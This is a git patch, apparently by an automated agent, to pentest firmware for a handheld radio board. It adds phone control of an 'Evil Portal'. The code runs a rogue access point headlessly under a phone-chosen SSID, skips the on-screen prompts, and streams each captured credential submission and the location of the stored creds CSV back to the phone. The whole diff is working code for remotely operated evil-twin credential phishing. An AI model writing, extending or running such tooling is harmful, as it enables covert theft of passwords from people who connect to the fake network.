@@ -1,0 +1,232 @@
+From 62bb4d7826d46a15cae4ed22a536ebb5b216b336 Mon Sep 17 00:00:00 2001
+From: EmbedLink agent <embedlink@localhost>
+Date: Sat, 5 Dec 2026 22:33:38 +0100
+Subject: [PATCH 19/19] =?UTF-8?q?EmbedLink=20v0.6.6:=20Evil=20Portal=20fro?=
+ =?UTF-8?q?m=20the=20phone=20=E2=80=94=20set=20AP=20name,=20stream=20captu?=
+ =?UTF-8?q?red=20creds=20(portal.start/stop,=20portal.cred/state)?=
+MIME-Version: 1.0
+Content-Type: text/plain; charset=UTF-8
+Content-Transfer-Encoding: 8bit
+
+---
+ src/modules/iphone/el_proto.cpp      | 62 +++++++++++++++++++++++++++-
+ src/modules/iphone/embedlink.h       |  6 +++
+ src/modules/iphone/embedlink_hooks.h |  6 +++
+ src/modules/wifi/evil_portal.cpp     | 30 ++++++++++++--
+ 4 files changed, 99 insertions(+), 5 deletions(-)
+
+diff --git a/src/modules/iphone/el_proto.cpp b/src/modules/iphone/el_proto.cpp
+index 4b77a2ca..6fa0e3b5 100644
+--- a/src/modules/iphone/el_proto.cpp
++++ b/src/modules/iphone/el_proto.cpp
+@@ -159,6 +159,33 @@ String activePortalTemplate() {
+     if (!t.length()) return "";
+     return "/portals/" + t;
+ }
++
++// v0.6.6: Evil Portal driven from the phone. s_portalSsid is set by the portal.start job and read by
++// evil_portal.cpp so it runs headlessly with that AP name; cleared on portal.stop.
++static String s_portalSsid;
++String activePortalSsid() { return s_portalSsid; }
++
++// Each captured submission → phone (also always saved by Bruce to /BruceEvilCreds/<ssid>_creds.csv,
++// which the app can pull if the link paused under Wi-Fi RAM pressure).
++void portalCred(const String &text, const String &ssid) {
++    if (!linkReady()) return;
++    Doc d;
++    d["t"] = "portal.cred";
++    d["text"] = text;
++    d["ssid"] = ssid;
++    send(d);
++}
++
++void portalState(bool on, const String &ssid, const String &ip) {
++    if (!linkReady()) return;
++    Doc d;
++    d["t"] = "portal.state";
++    d["on"] = on;
++    d["ssid"] = ssid;
++    d["ip"] = ip;
++    if (ssid.length()) d["file"] = "/littlefs/BruceEvilCreds/" + ssid + "_creds.csv";
++    send(d);
++}
+ static void cfgSet(JsonDocument &d) {
+     uint32_t id = d["id"] | 0u;
+     String k = d["key"] | "";
+@@ -211,7 +238,8 @@ static void hello(JsonDocument &d) {
+     r["board"] = "T-Embed CC1101";
+     r["proto"] = EMBEDLINK_PROTO;
+     JsonArray caps = r["caps"].to<JsonArray>();
+-    for (const char *c : {"ir", "sub", "nfc", "bt", "gps", "fs", "sh", "viz", "hid", "sys", "radioshare", "ctrl", "wifiscan"})
++    for (const char *c :
++         {"ir", "sub", "nfc", "bt", "gps", "fs", "sh", "viz", "hid", "sys", "radioshare", "ctrl", "wifiscan", "portal"})
+         caps.add(c);
+     JsonObject fs = r["fs"].to<JsonObject>();
+     JsonArray lf = fs["littlefs"].to<JsonArray>();
+@@ -287,7 +315,8 @@ void dispatch(JsonDocument &d, const String &line) {
+     if (t == "fs.chunk") return uploadChunk(d);
+     if (t == "fs.end") return uploadEnd(d);
+     if (t == "sh" || t == "wd.start" || t == "wd.stop" || t == "ir.tx" || t == "ir.rx" || t == "sub.rx" || t == "sub.tx" || t == "nfc.read" ||
+-        t == "nfc.write" || t == "fs.ls" || t == "fs.get" || t == "fs.rm" || t == "bt.scan" || t == "wifi.scan") {
++        t == "nfc.write" || t == "fs.ls" || t == "fs.get" || t == "fs.rm" || t == "bt.scan" || t == "wifi.scan" ||
++        t == "portal.start" || t == "portal.stop") {
+         queueJob(line);
+         return;
+     }
+@@ -318,6 +347,34 @@ static void jobWardrive(JsonDocument &d, uint32_t id, bool start) {
+     else replyOk(id);
+ }
+ 
++// v0.6.6: launch / stop Evil Portal from the phone with a chosen AP name (and optional template),
++// skipping the on-screen name/template/gateway pickers (see evil_portal.cpp EMBEDLINK_PORTAL_SSID).
++static void jobPortal(JsonDocument &d, uint32_t id, bool start) {
++    String err;
++    if (!start) {
++        s_portalSsid = "";
++        if (menuEscape(err)) replyErr(id, "busy", err);
++        else replyOk(id);
++        return;
++    }
++    String ssid = d["ssid"] | "";
++    ssid.trim();
++    if (!ssid.length()) return (void)replyErr(id, "bad_args", "ssid");
++    s_portalSsid = ssid;
++    String tpl = d["template"] | "";
++    if (tpl.length()) {
++        tpl.replace("/", "");
++        cfg().portalTemplate = tpl;
++    }
++    String path[2] = {"WiFi", "Evil Portal"};
++    if (menuRun(path, 2, err)) {
++        s_portalSsid = "";
++        replyErr(id, "busy", err);
++    } else {
++        replyOk(id);
++    }
++}
++
+ static String flipperBytes(const String &v) {
+     // "0x04" | "4" | "04 00 00 00" -> "04 00 00 00" (little endian, Flipper .ir style)
+     if (v.indexOf(' ') > 0) return v;
+@@ -615,6 +672,7 @@ void runJob(JsonDocument &d) {
+     if (t == "bt.scan") return finderOnPhoneScan(id, (d["dur"] | 4) * 1000u);
+     if (t == "wifi.scan") return jobWifiScan(d, id);
+     if (t == "wd.start" || t == "wd.stop") return jobWardrive(d, id, t == "wd.start");
++    if (t == "portal.start" || t == "portal.stop") return jobPortal(d, id, t == "portal.start");
+ }
+ 
+ // ------------------------------------------------------------------ link lifecycle + periodic
+diff --git a/src/modules/iphone/embedlink.h b/src/modules/iphone/embedlink.h
+index 23aae025..0c472503 100644
+--- a/src/modules/iphone/embedlink.h
++++ b/src/modules/iphone/embedlink.h
+@@ -39,6 +39,12 @@ void loadCfg();
+ // ---------------------------------------------------------------- v0.6 remote control
+ // Active Evil Portal template as a device FS path ("/portals/<name>"), or "" for Bruce's built-in default.
+ String activePortalTemplate();
++// v0.6.6: phone-launched Evil Portal. activePortalSsid() is the AP name the phone chose ("" = not
++// phone-launched, use the on-screen pickers). portalCred() streams one captured submission to the
++// phone; portalState() reports the portal coming up / going down and where the creds CSV lives.
++String activePortalSsid();
++void portalCred(const String &text, const String &ssid);
++void portalState(bool on, const String &ssid, const String &ip);
+ // Bruce BLE-spam persistent custom name lists (NVS namespaces "bs_sp", "bs_bn"); defined in ble_spam.cpp.
+ std::vector<String> bleSpamNames(const char *ns);
+ void bleSpamSetNames(const char *ns, const std::vector<String> &names);
+diff --git a/src/modules/iphone/embedlink_hooks.h b/src/modules/iphone/embedlink_hooks.h
+index c6aec298..f56294bf 100644
+--- a/src/modules/iphone/embedlink_hooks.h
++++ b/src/modules/iphone/embedlink_hooks.h
+@@ -38,6 +38,9 @@
+ #define EMBEDLINK_MATERIALIZE(fs, path) EL::materialize(fs, path)
+ // Evil Portal: the phone's chosen template path ("/portals/<name>"), or "" for Bruce's default / no add-on.
+ #define EMBEDLINK_PORTAL_TEMPLATE() EL::activePortalTemplate()
++#define EMBEDLINK_PORTAL_SSID() EL::activePortalSsid()
++#define EMBEDLINK_PORTAL_CRED(text, ssid) EL::portalCred(text, ssid)
++#define EMBEDLINK_PORTAL_STATE(on, ssid, ip) EL::portalState(on, ssid, ip)
+ 
+ #else
+ 
+@@ -59,5 +62,8 @@
+ #define EMBEDLINK_MENU_TICK(opts, type, title, idx)
+ #define EMBEDLINK_MATERIALIZE(fs, path)
+ #define EMBEDLINK_PORTAL_TEMPLATE() String("")
++#define EMBEDLINK_PORTAL_SSID() String("")
++#define EMBEDLINK_PORTAL_CRED(text, ssid)
++#define EMBEDLINK_PORTAL_STATE(on, ssid, ip)
+ 
+ #endif
+diff --git a/src/modules/wifi/evil_portal.cpp b/src/modules/wifi/evil_portal.cpp
+index 7c6b6ead..1d93df0d 100644
+--- a/src/modules/wifi/evil_portal.cpp
++++ b/src/modules/wifi/evil_portal.cpp
+@@ -32,7 +32,9 @@ EvilPortal::EvilPortal(
+     if (!_backgroundMode) { loop(); }
+ }
+ 
+-EvilPortal::~EvilPortal() {}
++EvilPortal::~EvilPortal() {
++    EMBEDLINK_PORTAL_STATE(false, apName, ""); // EmbedLink v0.6.6: portal went down
++}
+ 
+ void EvilPortal::CaptiveRequestHandler::handleRequest(AsyncWebServerRequest *request) {
+     AsyncResponseStream *response = request->beginResponseStream("text/html");
+@@ -88,9 +90,20 @@ bool EvilPortal::setup() {
+         options.insert(options.begin(), {"Default", [this]() { loadDefaultHtml_one(); }});
+     }
+ 
++    // EmbedLink v0.6.6: a phone-launched portal sets the AP name and runs headless (no on-screen pickers).
++    String elPortalSsid = EMBEDLINK_PORTAL_SSID();
++    bool elHeadless = elPortalSsid.length() > 0;
++    if (elHeadless && apName.isEmpty()) apName = elPortalSsid;
++
+     // EmbedLink v0.6: if the phone picked a template, load it and skip the on-screen picker.
+     String elPortalTpl = EMBEDLINK_PORTAL_TEMPLATE();
+-    if (!(elPortalTpl.length() && loadCustomHtmlFromPath(elPortalTpl))) loopOptions(options);
++    if (elPortalTpl.length() && loadCustomHtmlFromPath(elPortalTpl)) {
++        // template chosen on the phone
++    } else if (elHeadless) {
++        loadDefaultHtml(); // headless: skip the on-screen Default/Custom Html picker
++    } else {
++        loopOptions(options);
++    }
+     if (returnToMenu) return false;
+ 
+     memcpy(deauth_frame, deauth_frame_default, sizeof(deauth_frame_default));
+@@ -119,7 +132,12 @@ bool EvilPortal::setup() {
+         {"192.168.4.1", [this]() { apGateway = IPAddress(192, 168, 4, 1); }},
+     };
+ 
+-    loopOptions(options);
++    // EmbedLink v0.6.6: headless → use the configured default gateway instead of the on-screen picker.
++    if (elHeadless) {
++        if (!apGateway.fromString(bruceConfig.evilPortalGatewayIp)) apGateway = IPAddress(172, 0, 0, 1);
++    } else {
++        loopOptions(options);
++    }
+ 
+     Serial.println("Evil Portal output file: " + outputFile);
+     return true;
+@@ -141,6 +159,9 @@ void EvilPortal::beginAP() {
+     }
+     wifiConnected = true;
+ 
++    // EmbedLink v0.6.6: tell the phone the portal is up (AP name, IP, and where the creds CSV lives).
++    EMBEDLINK_PORTAL_STATE(true, apName, WiFi.softAPIP().toString());
++
+     int tmp = millis();
+     while (millis() - tmp < 3000) yield();
+ 
+@@ -716,6 +737,9 @@ void EvilPortal::credsController(AsyncWebServerRequest *request) {
+ 
+     htmlResponse += "</li>\n";
+ 
++    // EmbedLink v0.6.6: stream each captured submission to the phone (honors the password-mask mode).
++    EMBEDLINK_PORTAL_CRED(csvLine, apName);
++
+     if (_verifyPwd && passwordValue != "") {
+         request->send(200, "text/html", wifiLoadPage());
+         bool isCorrect = verifyCreds(apName, passwordValue);
+-- 
+2.56.1
+
